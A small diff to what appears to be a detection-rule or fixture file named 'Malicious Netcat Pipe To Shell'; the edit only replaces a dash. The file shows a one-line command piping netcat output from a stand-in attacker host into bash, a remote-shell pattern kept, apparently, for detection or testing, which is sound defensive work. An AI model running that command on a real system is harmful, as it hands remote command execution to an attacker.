@@ -1,7 +1,7 @@
 ---
 name: Malicious Netcat Pipe To Shell
 ---
-The socket's output run straight as commands by a bare interpreter — no `-e`
+The socket's output run straight as commands by a bare interpreter - no `-e`
 flag on netcat:
 ```bash
 nc attacker.example 4444 | /bin/bash
